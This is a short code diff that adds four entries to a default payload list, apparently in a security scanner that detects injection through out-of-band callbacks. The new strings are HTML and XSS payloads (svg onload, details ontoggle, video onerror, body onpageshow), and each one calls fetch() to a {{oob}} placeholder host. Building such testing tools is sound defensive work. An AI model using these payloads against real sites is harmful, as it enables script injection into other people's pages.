@@ -42,6 +42,10 @@ DEFAULT_PAYLOADS = [
     '<iframe src="{{oob}}"></iframe>',
     '![x]({{oob}})',
     '<meta http-equiv="refresh" content="0;url={{oob}}">',
+    '"><svg/onload="fetch(`{{oob}}`)">',
+    '<details open ontoggle="fetch(`{{oob}}`)">',
+    '<video><source onerror="fetch(`{{oob}}`)">',
+    '<body onpageshow="fetch(`{{oob}}`)">',
 ]
 
 
